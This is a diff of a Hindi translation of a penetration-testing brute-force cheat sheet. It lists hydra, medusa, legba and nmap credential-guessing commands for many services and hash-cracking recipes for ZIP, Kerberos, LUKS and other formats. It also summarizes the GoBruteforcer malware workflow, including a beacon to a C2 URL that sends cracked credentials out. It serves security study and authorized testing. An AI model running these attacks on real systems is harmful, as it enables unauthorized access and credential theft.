@@ -1,10 +1,10 @@
-# Brute Force - CheatSheet
+# <span class="translation-source-anchor" id="brute-force---cheatsheet"></span>ब्रूट फ़ोर्स - चीटशीट
 
 {{#include ../banners/hacktricks-training.md}}
 
-## Default Credentials
+## <span class="translation-source-anchor" id="default-credentials"></span>डिफ़ॉल्ट क्रेडेंशियल्स
 
-जिस technology का उपयोग किया जा रहा है, उसके default credentials के लिए **Google पर खोजें**, या **ये links आज़माएँ**:
+**Google पर खोजें** कि इस्तेमाल की जा रही तकनीक के डिफ़ॉल्ट क्रेडेंशियल्स क्या हैं, या **ये लिंक आज़माएँ**:
 
 - [**https://github.com/ihebski/DefaultCreds-cheat-sheet**](https://github.com/ihebski/DefaultCreds-cheat-sheet)
 - [**http://www.phenoelit.org/dpl/dpl.html**](http://www.phenoelit.org/dpl/dpl.html)
@@ -19,11 +19,11 @@
 - [**https://many-passwords.github.io/**](https://many-passwords.github.io)
 - [**https://theinfocentric.com/**](https://theinfocentric.com/)
 
-## **अपनी Dictionaries बनाएँ**
+## <span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**अपनी खुद की शब्द-सूचियाँ बनाएँ**
 
-Target के बारे में जितनी संभव हो उतनी जानकारी इकट्ठा करें और एक custom dictionary बनाएँ। ये tools मदद कर सकते हैं:
+लक्ष्य के बारे में जितनी हो सके उतनी जानकारी जुटाएँ और एक कस्टम शब्द-सूची बनाएँ। ये टूल मददगार हो सकते हैं:
 
-### Crunch
+### <span class="translation-source-anchor" id="crunch"></span>क्रंच
 
 ```bash
 crunch 4 6 0123456789ABCDEF -o crunch1.txt #From length 4 to 6 using that alphabet
@@ -36,7 +36,7 @@ crunch 4 4 -f /usr/share/crunch/charset.lst mixalpha # Only length 4 using chars
 crunch 6 8 -t ,@@^^%%
 ```
 
-### वेबसाइट-आधारित wordlists
+### <span class="translation-source-anchor" id="website-based-wordlists"></span>वेबसाइट-आधारित शब्द-सूचियाँ
 
 ```bash
 # Cewl gets words from the victims page
@@ -51,7 +51,7 @@ cat /path/to/js-urls.txt | python3 getjswords.py
 
 ### [CUPP](https://github.com/Mebus/cupp)
 
-पीड़ित के बारे में अपनी जानकारी (नाम, तारीखें...) के आधार पर पासवर्ड जनरेट करें.
+पीड़ित के बारे में अपनी जानकारी (नाम, तारीख़ें...) के आधार पर पासवर्ड बनाएँ
 
 ```
 python3 cupp.py -h
@@ -59,7 +59,7 @@ python3 cupp.py -h
 
 ### [Wister](https://github.com/cycurity/wister)
 
-एक wordlist generator tool, जिसमें आप शब्दों का एक सेट दे सकते हैं। यह दिए गए शब्दों के कई रूप बनाने की सुविधा देता है, जिससे किसी खास target के लिए उपयोगी एक अनूठी और आदर्श wordlist बनाई जा सकती है।
+शब्द-सूची बनाने वाला एक टूल, जिसमें आप शब्दों का एक सेट दे सकते हैं। यह दिए गए शब्दों के कई रूप बनाने की सुविधा देता है, जिससे किसी विशिष्ट लक्ष्य के लिए इस्तेमाल करने हेतु एक अनूठी और उपयुक्त शब्द-सूची बनाई जा सकती है।
 
 ```bash
 python3 wister.py -w jane doe 2022 summer madrid 1998 -c 1 2 3 4 5 -o wordlist.lst
@@ -82,7 +82,7 @@ Finished in 0.920s.
 
 ### [pydictor](https://github.com/LandGrey/pydictor)
 
-### Wordlists
+### <span class="translation-source-anchor" id="wordlists"></span>शब्द-सूचियाँ
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -95,19 +95,19 @@ Finished in 0.920s.
 - [**https://hashkiller.io/listmanager**](https://hashkiller.io/listmanager)
 - [**https://github.com/Karanxa/Bug-Bounty-Wordlists**](https://github.com/Karanxa/Bug-Bounty-Wordlists)
 
-## इंटरनेट-व्यापी bruteforcer वर्कफ़्लो (Go-आधारित scanners से सबक)
+## <span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>इंटरनेट-व्यापी ब्रूट-फोर्सर कार्यप्रवाह (Go-आधारित स्कैनरों से मिले सबक)
 
-GoBruteforcer malware के scanning वर्कफ़्लो में निम्न व्यवहार देखे गए; सटीक मान sample के अनुसार अलग-अलग होते हैं।<sup>[[1]](#references)</sup>
+GoBruteforcer मैलवेयर के स्कैनिंग कार्यप्रवाह में निम्नलिखित व्यवहार देखे गए; सटीक मान नमूने के अनुसार बदलते हैं।<sup>[[1]](#references)</sup>
 
-- **आर्किटेक्चर के अनुसार tuned worker pools** बनाए रखें (उदाहरण के लिए, `x86_64/arm64` पर 95 concurrent workers, `i686` पर 85, `armv5tel` पर 35, और अन्य आर्किटेक्चर पर डिफ़ॉल्ट रूप से 50), सक्रिय workers की हर सेकंड जाँच करें, और संख्या लक्ष्य से कम होने पर नए workers शुरू करें; हर worker बाहर निकलने से पहले अधिकतम एक target IP संभालता है।
-- **यादृच्छिक public IPv4s** जनरेट करें, लेकिन स्पष्ट रूप से unroutable और चुनी हुई operator-avoided ranges को छोड़ दें: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, cloud-heavy `/8`s (`3/15/16/56`) और DoD-associated `/8`s (`6/7/11/21/22/26/28/29/30/33/55/214/215`)।
-- **Cleartext logins** आज़माने से पहले कम timeout (~2s) के साथ **service port को probe करें** (FTP/21, MySQL/3306, Postgres/5432, HTTP/80 पर phpMyAdmin) और C2 credential fetch विफल होने पर **छोटी builtin credential list** का इस्तेमाल करें।
-- आम browser User-Agent का दोबारा इस्तेमाल करके, सामान्य ट्रैफ़िक में घुलने-मिलने के लिए **hits को** ऐसे छोटे HTTP GET beacons के ज़रिए **exfiltrate करें**: `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (service codes जैसे `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`)।
-- **phpMyAdmin spray** में `GET /index.php?lang=en` के साथ लगभग 80 संभावित paths पर brute-force किया जा सकता है, PMA markers (`pmahomme` theme/`phpmyadmin.css`/`navigation.php`) का पता लगाया जा सकता है और auth का तरीका चुनने के लिए `codemirror.css?v=X.Y.Z` को parse किया जा सकता है: `<4.9` versions में GET params `pma_username`/`pma_password` स्वीकार किए जाते हैं; `>=4.9` versions में `server=1`, CSRF `token` और वही creds इस्तेमाल करके POST किया जाता है।
+- **आर्किटेक्चर के अनुसार अनुकूलित वर्कर पूल** बनाए रखें (उदाहरण के लिए, `x86_64/arm64` पर एक साथ 95 वर्कर, `i686` पर 85, `armv5tel` पर 35 और अन्य आर्किटेक्चर पर डिफ़ॉल्ट रूप से 50)। सक्रिय वर्करों की हर सेकंड जाँच करें और उनकी संख्या लक्ष्य से कम होने पर नए वर्कर शुरू करें; हर वर्कर बाहर निकलने से पहले अधिकतम एक लक्ष्य IP संभालता है।
+- **रैंडम सार्वजनिक IPv4 पते** बनाएँ, लेकिन स्पष्ट रूप से रूट न हो सकने वाली और ऑपरेटर द्वारा टाली गई कुछ रेंज हटा दें: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, मल्टीकास्ट `>=224.0.0.0/4`, क्लाउड-प्रधान `/8` रेंज (`3/15/16/56`) और DoD-संबंधित `/8` रेंज (`6/7/11/21/22/26/28/29/30/33/55/214/215`)।
+- **सेवा पोर्ट की जाँच** कम समय-सीमा (~2 सेकंड) के साथ करें, फिर **क्लियरटेक्स्ट लॉगिन** (FTP/21, MySQL/3306, Postgres/5432, HTTP/80 पर phpMyAdmin) आज़माएँ। यदि C2 से क्रेडेंशियल्स प्राप्त करना विफल हो, तो **छोटी अंतर्निहित क्रेडेंशियल सूची** का इस्तेमाल करें।
+- **मिले हुए परिणामों को बाहर भेजें** , जैसे `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` जैसे छोटे HTTP GET बीकनों के ज़रिए (सेवा कोड: `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), और सामान्य ब्राउज़र User-Agent का दोबारा इस्तेमाल करके सामान्य ट्रैफ़िक में घुल-मिल जाएँ।
+- **phpMyAdmin स्प्रे** में `GET /index.php?lang=en` के ज़रिए लगभग 80 संभावित पथों पर ब्रूट-फोर्स किया जा सकता है। PMA संकेतकों (`pmahomme` थीम/`phpmyadmin.css`/`navigation.php`) का पता लगाएँ और प्रमाणीकरण का तरीका तय करने के लिए `codemirror.css?v=X.Y.Z` पार्स करें: `<4.9` से पुराने संस्करण GET पैरामीटर `pma_username`/`pma_password` स्वीकार करते हैं; `>=4.9` से नए संस्करण `server=1`, CSRF `token` और उन्हीं क्रेडेंशियल्स के साथ POST का इस्तेमाल करते हैं।
 
-## सेवाएँ
+## <span class="translation-source-anchor" id="services"></span>सर्विस
 
-Service name के अनुसार वर्णक्रम में व्यवस्थित।
+सेवा के नाम के वर्णक्रमानुसार क्रमबद्ध।
 
 ### AFP
 
@@ -127,7 +127,7 @@ msf> run
 nmap --script ajp-brute -p 8009 <IP>
 ```
 
-### AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM और Solace)
+### <span class="translation-source-anchor" id="amqp-activemq-rabbitmq-qpid-joram-and-solace"></span>AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM और Solace)
 
 ```bash
 legba amqp --target localhost:5672 --username admin --password data/passwords.txt [--amql-ssl]
@@ -177,11 +177,11 @@ medusa -u root -P 500-worst-passwords.txt -h <IP> -M ftp
 legba ftp --username admin --password wordlists/passwords.txt --target localhost:21
 ```
 
-### HTTP सामान्य Brute Force
+### <span class="translation-source-anchor" id="http-generic-brute"></span>HTTP सामान्य ब्रूट-फोर्स
 
 #### [**WFuzz**](../pentesting-web/web-tool-wfuzz.md)
 
-### HTTP Basic Auth
+### <span class="translation-source-anchor" id="http-basic-auth"></span>HTTP बेसिक प्रमाणीकरण
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst sizzle.htb.local http-get /certsrv/
@@ -197,16 +197,16 @@ legba http.ntlm1 --domain example.org --workstation client --username admin --pa
 legba http.ntlm2 --domain example.org --workstation client --username admin --password wordlists/passwords.txt --target https://localhost:8888/
 ```
 
-### HTTP - Post फ़ॉर्म
+### <span class="translation-source-anchor" id="http---post-form"></span>HTTP - पोस्ट फ़ॉर्म
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst domain.htb  http-post-form "/path/index.php:name=^USER^&password=^PASS^&enter=Sign+in:Login name or password is incorrect" -V
 # Use https-post-form mode for https
 ```
 
-https के लिए आपको "http-post-form" को "**https-post-form" में बदलना होगा
+http**s** के लिए आपको "http-post-form" को बदलकर "**https-post-form"** करना होगा
 
-### **HTTP - CMS --** (W)ordpress, (J)oomla या (D)rupal या (M)oodle
+### <span class="translation-source-anchor" id="http---cms----wordpress-joomla-or-drupal-or-moodle"></span>**HTTP - CMS --** (W)ordpress, (J)oomla या (D)rupal या (M)oodle
 
 ```bash
 cmsmap -f W/J/D/M -u a -p a https://wordpress.com
@@ -345,13 +345,13 @@ nmap --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> <IP>
 legba oracle --target localhost:1521 --oracle-database SYSTEM --username admin --password data/passwords.txt
 ```
 
-**patator** के साथ **oracle_login** का उपयोग करने के लिए आपको यह **इंस्टॉल** करना होगा:
+**oracle_login** को **patator** के साथ उपयोग करने के लिए आपको यह **इंस्टॉल** करना होगा:
 
 ```bash
 pip3 install cx_Oracle --upgrade
 ```
 
-[ऑफ़लाइन OracleSQL hash bruteforce](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**versions 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** और **11.2.0.3**):
+[ऑफ़लाइन OracleSQL हैश ब्रूट-फ़ोर्स](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**संस्करण 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** और **11.2.0.3**):
 
 ```bash
  nmap -p1521 --script oracle-brute-stealth --script-args oracle-brute-stealth.sid=DB11g -n 10.11.21.30
@@ -384,7 +384,7 @@ legba pgsql --username admin --password wordlists/passwords.txt --target localho
 
 ### PPTP
 
-आप इंस्टॉल करने के लिए `.deb` पैकेज यहाँ से डाउनलोड कर सकते हैं: [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
+इंस्टॉल करने के लिए आप [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/) से `.deb` पैकेज डाउनलोड कर सकते हैं
 
 ```bash
 sudo dpkg -i thc-pptp-bruter*.deb #Install the package
@@ -410,7 +410,7 @@ legba redis --target localhost:6379 --username admin --password data/passwords.t
 
 ### Rexec
 
-पासवर्ड-प्रमाणित Rexec सेवा के व्यवहार के लिए, [Pentesting Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md) देखें।
+पासवर्ड-प्रमाणित Rexec सेवा के व्यवहार के लिए, [Rexec का पेंटेस्ट (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md) देखें।
 
 ```bash
 hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
@@ -418,7 +418,7 @@ hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
 
 ### Rlogin
 
-trusted-host authentication और terminal access के लिए, [Pentesting Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp) देखें।
+विश्वसनीय-होस्ट प्रमाणीकरण और टर्मिनल एक्सेस के लिए, [Rlogin का पेंटेस्ट (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp) देखें।
 
 ```bash
 hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
@@ -426,7 +426,7 @@ hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
 
 ### Rsh
 
-trusted-host authentication और remote commands के लिए, [Pentesting Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp) देखें।
+विश्वसनीय-होस्ट प्रमाणीकरण और रिमोट कमांड के लिए, [Rsh का पेंटेस्ट (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp) देखें।
 
 ```bash
 hydra -L <Username_list> rsh://<Victim_IP> -v -V
@@ -517,19 +517,19 @@ legba ssh --username admin --password wordlists/passwords.txt --target localhost
 legba ssh --username admin --password '@/some/path/*' --ssh-auth-mode key --target localhost:22
 ```
 
-#### कमज़ोर SSH keys / Debian predictable PRNG
+#### <span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>कमज़ोर SSH कुंजियाँ / Debian का पूर्वानुमेय PRNG
 
-कुछ systems में cryptographic material बनाने के लिए उपयोग किए जाने वाले random seed में ज्ञात खामियाँ होती हैं। इससे keyspace बहुत कम हो सकता है, जिसे [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute) जैसे tools से bruteforce किया जा सकता है। कमज़ोर keys के पहले से तैयार sets भी उपलब्ध हैं, जैसे [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh)।
+कुछ सिस्टम में क्रिप्टोग्राफ़िक सामग्री बनाने के लिए इस्तेमाल किए जाने वाले रैंडम सीड में ज्ञात खामियाँ होती हैं। इसके कारण कुंजी-क्षेत्र बहुत छोटा हो सकता है, जिसे [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute) जैसे टूल की मदद से बलपूर्वक खोजा जा सकता है। कमज़ोर कुंजियों के पहले से जनरेट किए गए सेट भी उपलब्ध हैं, जैसे [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh)।
 
-### STOMP (ActiveMQ, RabbitMQ, HornetQ और OpenMQ)
+### <span class="translation-source-anchor" id="stomp-activemq-rabbitmq-hornetq-and-openmq"></span>STOMP (ActiveMQ, RabbitMQ, HornetQ और OpenMQ)
 
-STOMP text protocol एक व्यापक रूप से उपयोग किया जाने वाला messaging protocol है, जो RabbitMQ, ActiveMQ, HornetQ और OpenMQ जैसी लोकप्रिय message queueing services के साथ **निर्बाध संचार और परस्पर क्रिया की सुविधा देता है**। यह messages के आदान-प्रदान और विभिन्न messaging operations को करने का एक मानकीकृत और कुशल तरीका प्रदान करता है।
+STOMP टेक्स्ट प्रोटोकॉल एक व्यापक रूप से इस्तेमाल किया जाने वाला मैसेजिंग प्रोटोकॉल है, जो RabbitMQ, ActiveMQ, HornetQ और OpenMQ जैसी लोकप्रिय मैसेज क्यूइंग सेवाओं के साथ **निर्बाध संचार और परस्पर क्रिया की सुविधा देता है**। यह संदेशों के आदान-प्रदान और विभिन्न मैसेजिंग कार्रवाइयों को करने का एक मानकीकृत और कुशल तरीका प्रदान करता है।
 
 ```bash
 legba stomp --target localhost:61613 --username admin --password data/passwords.txt
 ```
 
-### Telnet
+### <span class="translation-source-anchor" id="telnet"></span>टेलनेट
 
 ```bash
 hydra -l root -P passwords.txt [-t 32] <IP> telnet
@@ -570,23 +570,23 @@ crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 ```
 
 
-## स्थानीय
+## <span class="translation-source-anchor" id="local"></span>स्थानीय
 
-### ऑनलाइन क्रैकिंग डेटाबेस
+### <span class="translation-source-anchor" id="online-cracking-databases"></span>ऑनलाइन क्रैकिंग डेटाबेस
 
 - [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 और SHA1)
-- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1, ESS/SSP के साथ या बिना, और किसी भी challenge की value के साथ)
-- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hashes, WPA2 captures और MSOffice, ZIP, PDF आदि archives)
-- [https://crackstation.net/](https://crackstation.net) (Hashes)
+- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1, ESS/SSP के साथ या बिना, और किसी भी चैलेंज मान के साथ)
+- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (हैश, WPA2 कैप्चर और MSOffice, ZIP, PDF... अभिलेखागार)
+- [https://crackstation.net/](https://crackstation.net) (हैश)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
-- [https://gpuhash.me/](https://gpuhash.me) (Hashes और file hashes)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashes)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hashes)
+- [https://gpuhash.me/](https://gpuhash.me) (हैश और फ़ाइल हैश)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (हैश)
+- [https://www.cmd5.org/](https://www.cmd5.org) (हैश)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
 
-Hash को brute force करने से पहले इसे देखें।
+हैश पर ब्रूट फोर्स करने से पहले इसे देखें।
 
 ### ZIP
 
@@ -606,9 +606,9 @@ hashcat.exe -m 13600 -a 0 .\hashzip.txt .\wordlists\rockyou.txt
 .\hashcat.exe -m 13600 -i -a 0 .\hashzip.txt #Incremental attack
 ```
 
-#### ज्ञात प्लेनटेक्स्ट ZIP अटैक
+#### <span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>ज्ञात प्लेनटेक्स्ट ज़िप अटैक
 
-जब आपको एन्क्रिप्शन से पहले स्ट्रीम के कम-से-कम 12 बाइट्स का पता हो, जिनमें 8 लगातार बाइट्स शामिल हों, तो **ZipCrypto** एंट्रीज़ पर [`bkcrack`](https://github.com/kimci86/bkcrack) का इस्तेमाल करें। Stored एंट्री में मूल फ़ाइल के बाइट्स स्ट्रीम के रूप में दिखते हैं। DEFLATE एंट्री के लिए, केवल मूल फ़ाइल जानना पर्याप्त नहीं है: इस अटैक के लिए मेल खाते कंप्रेस्ड बाइट्स चाहिए, जो कंप्रेसर और उसकी सेटिंग्स पर निर्भर करते हैं। `bkcrack` आंतरिक keys रिकवर करता है; मूल पासवर्ड रिकवर करना वैकल्पिक है।<sup>[[16]](#references)[[17]](#references)</sup> ZIP की संरचनात्मक जाँच के लिए [ZIP tricks](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) देखें।
+जब आपको एन्क्रिप्शन से पहले स्ट्रीम के कम-से-कम 12 बाइट पता हों, जिनमें लगातार 8 बाइट शामिल हों, तो **ZipCrypto** प्रविष्टियों पर [`bkcrack`](https://github.com/kimci86/bkcrack) का उपयोग करें। स्टोर की गई प्रविष्टि में मूल फ़ाइल के बाइट उसी स्ट्रीम के रूप में दिखाई देते हैं। DEFLATE प्रविष्टि के लिए, केवल मूल फ़ाइल जानना काफ़ी नहीं है: इस हमले के लिए मेल खाते संपीड़ित बाइट चाहिए, जो कंप्रेसर और उसकी सेटिंग पर निर्भर करते हैं। `bkcrack` आंतरिक कुंजियाँ पुनर्प्राप्त करता है; मूल पासवर्ड पुनर्प्राप्त करना वैकल्पिक है।<sup>[[16]](#references)[[17]](#references)</sup> संरचनात्मक ZIP विश्लेषण के लिए [ZIP ट्रिक्स](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) देखें।
 
 ```bash
 bkcrack -L encrypted.zip  # identify ZipCrypto and Store/Deflate entries
@@ -644,9 +644,9 @@ sudo apt-get install qpdf
 qpdf --password=<PASSWORD> --decrypt encrypted.pdf plaintext.pdf
 ```
 
-### PDF Owner पासवर्ड
+### <span class="translation-source-anchor" id="pdf-owner-password"></span>PDF स्वामी का पासवर्ड
 
-PDF Owner पासवर्ड crack करने के लिए यह देखें: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
+PDF स्वामी का पासवर्ड क्रैक करने के लिए यह देखें: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
 
 ### JWT
 
@@ -662,7 +662,7 @@ python jwt2john.py eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJkYXRhIjoie1widXNlcm5h
 john jwt.john #It does not work with Kali-John
 ```
 
-### NTLM cracking
+### <span class="translation-source-anchor" id="ntlm-cracking"></span>NTLM क्रैकिंग
 
 ```bash
 Format:USUARIO:ID:HASH_LM:HASH_NT:::
@@ -680,7 +680,7 @@ keepass2john -k <file-password> file.kdbx > hash # The keepass is also using a f
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-### Keberoasting
+### <span class="translation-source-anchor" id="keberoasting"></span>केबरोस्टिंग
 
 ```bash
 john --format=krb5tgs --wordlist=passwords_kerb.txt hashes.kerberoast
@@ -688,9 +688,9 @@ hashcat -m 13100 --force -a 0 hashes.kerberoast passwords_kerb.txt
 ./tgsrepcrack.py wordlist.txt 1-MSSQLSvc~sql01.medin.local~1433-MYDOMAIN.LOCAL.kirbi
 ```
 
-### Lucks इमेज
+### <span class="translation-source-anchor" id="lucks-image"></span>Lucks इमेज
 
-#### विधि 1
+#### <span class="translation-source-anchor" id="method-1"></span>विधि 1
 
 इंस्टॉल करें: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
 
@@ -701,7 +701,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-#### विधि 2
+#### <span class="translation-source-anchor" id="method-2"></span>विधि 2
 
 ```bash
 cryptsetup luksDump backup.img #Check that the payload offset is set to 4096
@@ -722,7 +722,7 @@ mount /dev/mapper/mylucksopen /mnt
 dbuser:$mysqlna$112233445566778899aabbccddeeff1122334455*73def07da6fba5dcc1b19c918dbd998e0d1f3f9d
 ```
 
-### PGP/GPG निजी कुंजी
+### <span class="translation-source-anchor" id="pgpgpg-private-key"></span>PGP/GPG निजी कुंजी
 
 ```bash
 gpg2john private_pgp.key #This will generate the hash and save it in a file
@@ -733,16 +733,16 @@ john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 
 <figure><img src="../images/image (663).png" alt=""><figcaption></figcaption></figure>
 
-### DPAPI Master Key
+### <span class="translation-source-anchor" id="dpapi-master-key"></span>DPAPI मास्टर कुंजी
 
-[https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) का उपयोग करें और फिर john चलाएँ
+[https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) का उपयोग करें और फिर john
 
-### Open Office पासवर्ड से सुरक्षित कॉलम
+### <span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>Office का पासवर्ड-संरक्षित कॉलम खोलें
 
-अगर आपके पास पासवर्ड से सुरक्षित कॉलम वाली xlsx फ़ाइल है, तो आप उसे असुरक्षित कर सकते हैं:
+यदि आपके पास ऐसा xlsx फ़ाइल है जिसमें कोई कॉलम पासवर्ड से सुरक्षित है, तो आप उसे असुरक्षित कर सकते हैं:
 
-- **इसे google drive पर अपलोड करें** और पासवर्ड अपने आप हटा दिया जाएगा
-- इसे **मैन्युअल रूप से हटाने** के लिए:
+- **इसे Google Drive पर अपलोड करें** और पासवर्ड अपने-आप हटा दिया जाएगा
+- इसे **हटाने** के लिए **मैन्युअल रूप से**:
 
 ```bash
 unzip file.xlsx
@@ -753,7 +753,7 @@ hashValue="hFq32ZstMEekuneGzHEfxeBZh3hnmO9nvv8qVHV8Ux+t+39/22E3pfr8aSuXISfrRV9UV
 zip -r file.xls .
 ```
 
-### PFX प्रमाणपत्र
+### <span class="translation-source-anchor" id="pfx-certificates"></span>PFX प्रमाणपत्र
 
 ```bash
 # From https://github.com/Ridter/p12tool
@@ -762,35 +762,35 @@ zip -r file.xls .
 crackpkcs12 -d /usr/share/wordlists/rockyou.txt ./cert.pfx
 ```
 
-## Tools
+## <span class="translation-source-anchor" id="tools"></span>टूल
 
-**Hash के उदाहरण:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
+**हैश के उदाहरण:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
 
-### Hash-identifier
+### <span class="translation-source-anchor" id="hash-identifier"></span>हैश पहचानकर्ता
 
 ```bash
 hash-identifier
 > <HASH>
 ```
 
-### शब्द-सूचियाँ
+### <span class="translation-source-anchor" id="wordlists-1"></span>वर्डलिस्ट
 
-- **Rockyou**
-- [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
-- [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- **रॉकयू**
+- [**संभावित-शब्दसूचियाँ**](https://github.com/berzerk0/Probable-Wordlists)
+- [**काओनाशी**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
+- [**Seclists - पासवर्ड**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
-### **Wordlist जनरेशन टूल्स**
+### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**वर्डलिस्ट बनाने के टूल**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** कॉन्फ़िगर किए जा सकने वाले base chars, keymap और routes वाला उन्नत keyboard-walk generator।
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** कॉन्फ़िगर किए जा सकने वाले बेस अक्षरों, कीमैप और रूट के साथ उन्नत कीबोर्ड-वॉक जनरेटर।
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
 ```
 
-### John mutation
+### <span class="translation-source-anchor" id="john-mutation"></span>John म्यूटेशन
 
-_**/etc/john/john.conf**_ पढ़ें और इसे configure करें
+_**/etc/john/john.conf**_ पढ़ें और इसे कॉन्फ़िगर करें
 
 ```bash
 john --wordlist=words.txt --rules --stdout > w_mutated.txt
@@ -799,21 +799,21 @@ john --wordlist=words.txt --rules=all --stdout > w_mutated.txt #Apply all rules
 
 ### Hashcat
 
-#### Hashcat attacks
+#### <span class="translation-source-anchor" id="hashcat-attacks"></span>Hashcat हमले
 
-- **Wordlist attack** (`-a 0`) rules के साथ
+- नियमों के साथ **वर्डलिस्ट हमला** (`-a 0`)
 
-**Hashcat** में पहले से ही **rules वाला एक फ़ोल्डर** शामिल है, लेकिन आप [**यहाँ अन्य दिलचस्प rules पा सकते हैं**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
+**Hashcat** में पहले से ही **नियमों वाला एक फ़ोल्डर** शामिल है, लेकिन आप [**यहाँ अन्य दिलचस्प नियम**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules) पा सकते हैं।
 
 ```
